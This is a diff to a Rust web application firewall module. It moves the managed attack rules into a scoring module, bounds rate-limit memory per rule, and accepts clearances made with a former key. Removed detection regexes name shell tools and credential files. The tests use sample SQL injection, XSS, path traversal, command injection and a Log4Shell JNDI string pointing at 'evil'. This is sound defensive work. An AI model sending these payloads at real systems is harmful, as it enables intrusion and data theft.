@@ -1,15 +1,14 @@
 //! Web application firewall: custom rules, rate limiting, a managed ruleset
 //! for common attacks, a JavaScript challenge and the security event log.
 
-use crate::expr::{url_decode, ReqInfo};
+use crate::expr::ReqInfo;
 use crate::store::ZoneSnap;
-use regex::Regex;
 use ring::hmac;
 use serde::{Deserialize, Serialize};
 use std::collections::{HashMap, VecDeque};
 use std::net::IpAddr;
 use std::sync::atomic::{AtomicBool, Ordering};
-use std::sync::{LazyLock, Mutex};
+use std::sync::Mutex;
 use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
 
 const MAX_EVENTS: usize = 5000;
@@ -48,6 +47,10 @@ pub struct Event {
     /// The threat score of the client's address (see super::reputation).
     #[serde(default)]
     pub threat: i64,
+    /// A managed rule hit not sure enough to count towards the automatic
+    /// firewall (see super::wafscore::Hit::confident).
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub weak: bool,
 }
 
 /// What the edge should do with a request.
@@ -65,98 +68,37 @@ pub enum Verdict {
 
 // ------------------------------------------------------ managed rules ----
 
-#[derive(Clone, Copy, PartialEq)]
-enum Target {
-    /// Raw and URL-decoded path + query.
-    Uri,
-    /// Uri plus request body.
-    Args,
-    UserAgent,
-    /// Args plus every header value.
-    Everything,
-}
-
-struct Managed {
-    id: &'static str,
-    description: &'static str,
-    target: Target,
-    re: Regex,
-}
-
-static MANAGED: LazyLock<Vec<Managed>> = LazyLock::new(|| {
-    let rule = |id, description, target, pattern: &str| Managed {
-        id,
-        description,
-        target,
-        re: Regex::new(&format!("(?i){pattern}")).expect("managed rule regex"),
-    };
-    vec![
-        rule(
-            "100001",
-            "SQL injection",
-            Target::Args,
-            r"(\bunion\b[\s\S]{0,40}\bselect\b|\bselect\b[\s\S]{1,100}\bfrom\b[\s\S]{1,60}(information_schema|pg_catalog|sysobjects|mysql\.user)|'\s*(or|and)\s*'?\d+'?\s*=\s*'?\d+|\b(sleep|benchmark|pg_sleep)\s*\(\s*\d|\bwaitfor\s+delay\b|;\s*(drop|alter|truncate)\s+(table|database)\b|\bor\s+1\s*=\s*1\b|'\s*;?\s*--(\s|$))",
-        ),
-        rule(
-            "100002",
-            "Cross-site scripting",
-            Target::Args,
-            r"(<script\b|<\s*/\s*script\s*>|javascript:\s*\S|\bon(error|load|click|mouseover|focus|toggle)\s*=\s*\S|<iframe\b|<svg\b[^>]*\bon\w+\s*=|<img\b[^>]*\bon\w+\s*=)",
-        ),
-        rule(
-            "100003",
-            "Path traversal / file inclusion",
-            Target::Args,
-            r"(\.\./|\.\.\\|/etc/(passwd|shadow|hosts)\b|/proc/self/|\bc:\\windows\\|\b(php|file|expect|phar|zip)://)",
-        ),
-        rule(
-            "100004",
-            "Command injection",
-            Target::Args,
-            r"([;|`]\s*(cat|ls|id|whoami|uname|wget|curl|nc|ncat|bash|sh|python\d?|perl|powershell)\b(\s|$|[;|`/-])|&&\s*(cat|ls|id|whoami|uname|wget|curl|nc|bash|sh)\b|\$\(\s*(cat|ls|id|whoami|uname|wget|curl|bash|sh)\b|/bin/(ba)?sh\b|\bcmd\.exe\b)",
-        ),
-        rule(
-            "100005",
-            "Sensitive file probe",
-            Target::Uri,
-            r"(/\.env(\.[\w-]+)?($|\?)|/\.git/|/\.svn/|/\.hg/|/\.aws/|/\.ssh/|/wp-config\.php|/id_rsa\b|/\.htpasswd|/\.DS_Store|/web\.config($|\?)|\.(bak|sql|swp)($|\?))",
-        ),
-        rule(
-            "100006",
-            "Vulnerability scanner",
-            Target::UserAgent,
-            r"(sqlmap|nikto|nessus|acunetix|masscan|zgrab|nuclei|dirbuster|gobuster|wpscan|havij|openvas|w3af)",
-        ),
-        rule("100007", "Log4Shell / JNDI injection", Target::Everything, r"\$\{\s*(jndi\s*:|\$\{|(lower|upper|env|sys|date)\s*:)"),
-    ]
-});
-
-/// First managed rule matching the request, as `(id, description)`.
-pub fn managed_match(info: &ReqInfo, body: Option<&[u8]>) -> Option<(&'static str, &'static str)> {
-    let uri = info.uri();
-    let decoded = url_decode(&uri);
-    let twice = url_decode(&decoded);
-    let body_text = body.map(String::from_utf8_lossy);
-    let body_decoded = body_text.as_deref().map(url_decode);
-    let ua = info.header("user-agent");
-
-    MANAGED
-        .iter()
-        .find(|m| {
-            let hit = |s: &str| m.re.is_match(s);
-            let in_uri = || hit(&uri) || hit(&decoded) || (twice != decoded && hit(&twice));
-            let in_body = || body_text.as_deref().is_some_and(hit) || body_decoded.as_deref().is_some_and(hit);
-            match m.target {
-                Target::Uri => in_uri(),
-                Target::Args => in_uri() || in_body(),
-                Target::UserAgent => hit(ua),
-                Target::Everything => in_uri() || in_body() || info.headers.iter().any(|(_, v)| hit(v)),
-            }
-        })
-        .map(|m| (m.id, m.description))
+/// The managed rule a request trips with the default settings (medium
+/// sensitivity, no exceptions), as `(id, description)`; see super::wafscore.
+pub fn managed_match(info: &ReqInfo, body: Option<&[u8]>) -> Option<(String, String)> {
+    super::wafscore::check(info, body, &crate::items::Settings::default()).map(|h| (h.rule, h.description))
 }
 
 // ---------------------------------------------------------------- waf ----
+
+const MAX_COUNTERS: usize = 100_000;
+
+/// Make room among the rate limit counters: first those whose window is
+/// over (each by its own rule's period), then, when a flood of keys still
+/// fills them, only the counters of the rule with the most of them, so that
+/// a flood against one zone's rule never resets another zone's counts.
+fn prune_counters(counters: &mut HashMap<(String, String), Counter>, now: Instant) {
+    let live = |c: &Counter| c.blocked_until.is_some_and(|b| b > now) || now.saturating_duration_since(c.window_start) < c.period;
+    counters.retain(|_, c| live(c));
+    if counters.len() <= MAX_COUNTERS {
+        return;
+    }
+    let mut per_rule: HashMap<&str, usize> = HashMap::new();
+    for (rule, _) in counters.keys() {
+        *per_rule.entry(rule.as_str()).or_default() += 1;
+    }
+    let Some(top) = per_rule.into_iter().max_by_key(|(_, n)| *n).map(|(r, _)| r.to_string()) else { return };
+    // its clients over the limit stay blocked, unless they alone are too many
+    counters.retain(|(rule, _), c| *rule != top || c.blocked_until.is_some_and(|b| b > now));
+    if counters.len() > MAX_COUNTERS {
+        counters.retain(|(rule, _), _| *rule != top);
+    }
+}
 
 struct Counter {
     window_start: Instant,
@@ -164,6 +106,8 @@ struct Counter {
     started: u64,
     count: u32,
     blocked_until: Option<Instant>,
+    /// The rule's period (zero for a block another node told of).
+    period: Duration,
 }
 
 /// A client over a rate limit, as the nodes tell each other: the rule, what
@@ -200,6 +144,8 @@ pub struct Waf {
     /// The rate limit counts of the other nodes, and the hottest here for them.
     fleet: super::fleetrate::FleetRate,
     key: hmac::Key,
+    /// A key whose clearances are still taken, not made (see [`Waf::also_taking`]).
+    former: Option<hmac::Key>,
 }
 
 fn unix_now() -> u64 {
@@ -221,8 +167,25 @@ impl Waf {
     /// A WAF whose challenge clearances are derived from `secret`: every node
     /// started with the same secret accepts them, and they survive restarts.
     pub fn with_secret(secret: &[u8]) -> Self {
+        Waf::with_key(Self::derive(secret))
+    }
+
+    fn derive(secret: &[u8]) -> hmac::Key {
         let derived = hmac::sign(&hmac::Key::new(hmac::HMAC_SHA256, b"fucf challenge clearance"), secret);
-        Waf::with_key(hmac::Key::new(hmac::HMAC_SHA256, derived.as_ref()))
+        hmac::Key::new(hmac::HMAC_SHA256, derived.as_ref())
+    }
+
+    /// The same, also taking (never making) what was made with `former`:
+    /// the clearances, widget tokens and admissions nodes made with the
+    /// fleet's token before they had the edge secret (crate::fleetkey).
+    pub fn also_taking(mut self, former: Option<&[u8]>) -> Self {
+        self.former = former.map(Self::derive);
+        self
+    }
+
+    /// The keys a MAC is checked with: this node's, then the former one.
+    fn keys(&self) -> impl Iterator<Item = &hmac::Key> {
+        std::iter::once(&self.key).chain(self.former.as_ref())
     }
 
     fn with_key(key: hmac::Key) -> Self {
@@ -235,6 +198,7 @@ impl Waf {
             origin_logged: Mutex::default(),
             fleet: Default::default(),
             key,
+            former: None,
         }
     }
 
@@ -325,7 +289,11 @@ impl Waf {
     }
 
     fn log(&self, zone: &ZoneSnap, info: &ReqInfo, ray: &str, source: &'static str, rule: (&str, &str), action: &str) {
-        let event = Event {
+        self.record(Self::event(zone, info, ray, source, rule, action));
+    }
+
+    fn event(zone: &ZoneSnap, info: &ReqInfo, ray: &str, source: &'static str, rule: (&str, &str), action: &str) -> Event {
+        Event {
             ray_id: ray.to_string(),
             occurred_at: crate::store::now(),
             zone_id: zone.zone.id.clone(),
@@ -342,8 +310,8 @@ impl Waf {
             user_agent: info.header("user-agent").chars().take(512).collect(),
             asn: info.asn,
             threat: info.threat,
-        };
-        self.record(event);
+            weak: false,
+        }
     }
 
     /// The origin of a site could not be reached (source `origin`). The
@@ -399,6 +367,7 @@ impl Waf {
             user_agent: String::new(),
             asn: 0,
             threat: 0,
+            weak: false,
         });
     }
 
@@ -433,7 +402,7 @@ impl Waf {
     /// Whether `mac_hex` is [`Waf::mac`] of `data`.
     pub fn mac_ok(&self, data: &str, mac_hex: &str) -> bool {
         let bytes: Option<Vec<u8>> = (0..mac_hex.len() / 2).map(|i| mac_hex.get(i * 2..i * 2 + 2).and_then(|h| u8::from_str_radix(h, 16).ok())).collect();
-        mac_hex.len() == 64 && bytes.is_some_and(|m| hmac::verify(&self.key, data.as_bytes(), &m).is_ok())
+        mac_hex.len() == 64 && bytes.is_some_and(|m| self.keys().any(|key| hmac::verify(key, data.as_bytes(), &m).is_ok()))
     }
 
     pub fn clearance_token(&self, zone_id: &str, ip: IpAddr) -> String {
@@ -454,7 +423,7 @@ impl Waf {
                     .collect();
                 expiry > unix_now()
                     && mac_bytes
-                        .is_some_and(|m| hmac::verify(&self.key, format!("{zone_id}|{ip}|{expiry}").as_bytes(), &m).is_ok())
+                        .is_some_and(|m| self.keys().any(|key| hmac::verify(key, format!("{zone_id}|{ip}|{expiry}").as_bytes(), &m).is_ok()))
             })
     }
 
@@ -495,11 +464,11 @@ impl Waf {
         let mut counters = self.counters.lock().unwrap();
         for block in blocks {
             let left = block.until.saturating_sub(unix).min(86400);
-            if left == 0 || counters.len() > 100_000 {
+            if left == 0 || counters.len() > MAX_COUNTERS {
                 continue;
             }
             let until = now + Duration::from_secs(left);
-            let c = counters.entry((block.rule.clone(), block.key.clone())).or_insert(Counter { window_start: now, started: unix, count: 0, blocked_until: None });
+            let c = counters.entry((block.rule.clone(), block.key.clone())).or_insert(Counter { window_start: now, started: unix, count: 0, blocked_until: None, period: Duration::ZERO });
             if c.blocked_until.is_none_or(|have| have < until) {
                 c.blocked_until = Some(until);
             }
@@ -531,24 +500,18 @@ impl Waf {
         let period_secs = u64::from(period);
         let period = Duration::from_secs(period_secs);
         let mut counters = self.counters.lock().unwrap();
-        if counters.len() > 100_000 {
-            counters.retain(|_, c| c.blocked_until.is_some_and(|b| b > now) || now - c.window_start < period);
-            if counters.len() > 100_000 {
-                // bound memory even under a distributed IP flood within the active window
-                counters.retain(|_, c| c.blocked_until.is_some_and(|b| b > now));
-                if counters.len() > 100_000 {
-                    counters.clear();
-                }
-            }
+        if counters.len() > MAX_COUNTERS {
+            prune_counters(&mut counters, now);
         }
         let c = counters
             .entry((rule_id.to_string(), key.to_string()))
-            .or_insert(Counter { window_start: now, started: unix, count: 0, blocked_until: None });
+            .or_insert(Counter { window_start: now, started: unix, count: 0, blocked_until: None, period });
+        c.period = period;
         if let Some(until) = c.blocked_until {
             if until > now {
                 return Some((until - now).as_secs().max(1));
             }
-            *c = Counter { window_start: now, started: unix, count: 0, blocked_until: None };
+            *c = Counter { window_start: now, started: unix, count: 0, blocked_until: None, period };
         }
         if now - c.window_start >= period {
             c.window_start = now;
@@ -682,10 +645,19 @@ impl Waf {
         // 4b. managed ruleset
         let mode = zone.zone.settings.waf.as_str();
         if mode != "off" {
-            if let Some(hit) = managed_match(info, body) {
-                self.log(zone, info, ray, "managed", hit, mode);
+            let recent = info.ip.map(super::wafscore::recent).unwrap_or(0);
+            if let Some(hit) = super::wafscore::check_with(info, body, &zone.zone.settings, recent) {
+                let mut event = Self::event(zone, info, ray, "managed", (&hit.rule, &hit.description), mode);
+                event.weak = !hit.confident;
+                // what this address tried weighs on its next requests (see
+                // super::wafscore); a zone only logging lends no weight, as
+                // its hits do not count for the automatic firewall either
+                if let (Some(ip), true) = (info.ip, hit.confident && mode == "block") {
+                    super::wafscore::remember(ip, hit.score);
+                }
+                self.record(event);
                 if mode == "block" {
-                    return Verdict::Block { rule_id: hit.0.to_string() };
+                    return Verdict::Block { rule_id: hit.rule };
                 }
             }
         }
@@ -713,28 +685,31 @@ mod tests {
     #[test]
     fn managed_rules_catch_attacks() {
         let hit = |uri: &str| managed_match(&info(uri), None).map(|m| m.0);
-        assert_eq!(hit("/item?id=1%20UNION%20SELECT%20password%20FROM%20users"), Some("100001"));
-        assert_eq!(hit("/item?id=1'+or+'1'='1"), Some("100001"));
-        assert_eq!(hit("/login?user=admin'--"), Some("100001"));
-        assert_eq!(hit("/s?q=%3Cscript%3Ealert(1)%3C/script%3E"), Some("100002"));
-        assert_eq!(hit("/s?q=%253Cscript%253E"), Some("100002")); // double encoded
-        assert_eq!(hit("/s?q=<img src=x onerror=alert(1)>"), Some("100002"));
-        assert_eq!(hit("/download?file=../../../../etc/passwd"), Some("100003"));
-        assert_eq!(hit("/download?file=..%2f..%2fsecret"), Some("100003"));
-        assert_eq!(hit("/ping?host=8.8.8.8;cat+/etc/hostname"), Some("100004"));
-        assert_eq!(hit("/.env"), Some("100005"));
-        assert_eq!(hit("/.git/config"), Some("100005"));
-        assert_eq!(hit("/backup.sql"), Some("100005"));
-        assert_eq!(hit("/?x=${jndi:ldap://evil/a}"), Some("100007"));
+        assert_eq!(hit("/item?id=1%20UNION%20SELECT%20password%20FROM%20users").as_deref(), Some("100001"));
+        assert_eq!(hit("/item?id=1'+or+'1'='1").as_deref(), Some("100001"));
+        assert_eq!(hit("/login?user=admin'--").as_deref(), Some("100001"));
+        assert_eq!(hit("/s?q=%3Cscript%3Ealert(1)%3C/script%3E").as_deref(), Some("100002"));
+        assert_eq!(hit("/s?q=%253Cscript%253E").as_deref(), Some("100002")); // double encoded
+        assert_eq!(hit("/s?q=<img src=x onerror=alert(1)>").as_deref(), Some("100002"));
+        assert_eq!(hit("/download?file=../../../../etc/passwd").as_deref(), Some("100003"));
+        assert_eq!(hit("/download?file=..%2f..%2fsecret").as_deref(), Some("100003"));
+        assert_eq!(hit("/ping?host=8.8.8.8;cat+/etc/hostname").as_deref(), Some("100004"));
+        assert_eq!(hit("/.env").as_deref(), Some("100005"));
+        assert_eq!(hit("/.git/config").as_deref(), Some("100005"));
+        assert_eq!(hit("/backup.sql").as_deref(), Some("100005"));
+        assert_eq!(hit("/?x=${jndi:ldap://evil/a}").as_deref(), Some("100007"));
 
         let mut scanner = info("/");
         scanner.headers = vec![("user-agent".into(), "sqlmap/1.7".into())];
-        assert_eq!(managed_match(&scanner, None).map(|m| m.0), Some("100006"));
+        assert_eq!(managed_match(&scanner, None).map(|m| m.0).as_deref(), Some("100006"));
         let mut hdr = info("/");
         hdr.headers.push(("x-api-version".into(), "${jndi:ldap://evil/a}".into()));
-        assert_eq!(managed_match(&hdr, None).map(|m| m.0), Some("100007"));
+        assert_eq!(managed_match(&hdr, None).map(|m| m.0).as_deref(), Some("100007"));
         let body = b"comment=%3Cscript%3Ealert(1)%3C%2Fscript%3E";
-        assert_eq!(managed_match(&info("/post"), Some(body)).map(|m| m.0), Some("100002"));
+        let mut form = info("/post");
+        form.headers.push(("content-type".into(), "application/x-www-form-urlencoded".into()));
+        assert_eq!(managed_match(&form, Some(body)).map(|m| m.0).as_deref(), Some("100002"));
+        assert_eq!(managed_match(&info("/post"), Some(body)).map(|m| m.0).as_deref(), Some("100002"), "a form without its content type");
     }
 
     #[test]
@@ -752,10 +727,10 @@ mod tests {
             "/q?expr=1%2B1%3D2&note=it's+fine",
             "/callback?redirect=https://example.com/home",
         ] {
-            assert_eq!(managed_match(&info(uri), None).map(|m| m.0), None, "{uri}");
+            assert_eq!(managed_match(&info(uri), None), None, "{uri}");
         }
         let json = br#"{"name":"O'Brien","bio":"I select the best options from a list; or so I think."}"#;
-        assert_eq!(managed_match(&info("/api"), Some(json)).map(|m| m.0), None);
+        assert_eq!(managed_match(&info("/api"), Some(json)), None);
     }
 
     #[test]
@@ -832,6 +807,27 @@ mod tests {
     }
 
     #[test]
+    fn a_flood_of_keys_on_one_rule_does_not_reset_another_rules_counts() {
+        let waf = Waf::new();
+        let victim = "198.51.100.7";
+        assert_eq!(waf.count("zone-b-login", victim, 3, 600, 600), None);
+        assert_eq!(waf.count("zone-b-login", victim, 3, 600, 600), None);
+        assert_eq!(waf.count("zone-b-login", victim, 3, 600, 600), None);
+        // one more is over: blocked; a second client is near its limit
+        assert!(waf.count("zone-b-login", victim, 3, 600, 600).is_some());
+        assert_eq!(waf.count("zone-b-login", "198.51.100.8", 3, 600, 600), None);
+        assert_eq!(waf.count("zone-b-login", "198.51.100.8", 3, 600, 600), None);
+        // a flood of fresh keys against another zone's rule, all in their window
+        for i in 0..(MAX_COUNTERS as u32 + 10) {
+            waf.count("zone-a-flood", &format!("k{i}"), 1000, 600, 0);
+        }
+        assert!(waf.count("zone-b-login", victim, 3, 600, 600).is_some(), "still blocked");
+        assert_eq!(waf.count("zone-b-login", "198.51.100.8", 3, 600, 600), None);
+        assert!(waf.count("zone-b-login", "198.51.100.8", 3, 600, 600).is_some(), "its count was kept");
+        assert!(waf.counters.lock().unwrap().len() <= MAX_COUNTERS + 1, "memory stays bounded");
+    }
+
+    #[test]
     fn clearance_tokens() {
         let waf = Waf::new();
         let mut req = info("/");
@@ -852,6 +848,15 @@ mod tests {
         let mut req = info("/");
         req.headers.push(("cookie".into(), format!("{CLEARANCE_COOKIE}={}", a.clearance_token("z", req.ip.unwrap()))));
         assert!(a.has_clearance("z", &req) && b.has_clearance("z", &req) && !c.has_clearance("z", &req));
+        // an upgraded full node makes clearances with the new secret and still takes the old ones;
+        // an accelerate node with a credential knows only the new one
+        let full = Waf::with_secret(b"edge").also_taking(Some(b"fleet"));
+        let accel = Waf::with_secret(b"edge");
+        assert!(full.has_clearance("z", &req) && !accel.has_clearance("z", &req), "made with the token before the upgrade");
+        let mut req = info("/");
+        req.headers.push(("cookie".into(), format!("{CLEARANCE_COOKIE}={}", full.clearance_token("z", req.ip.unwrap()))));
+        assert!(accel.has_clearance("z", &req) && !a.has_clearance("z", &req));
+        assert!(accel.mac_ok("x", &full.mac("x")) && full.mac_ok("x", &a.mac("x")) && !accel.mac_ok("x", &a.mac("x")));
     }
 
     #[test]
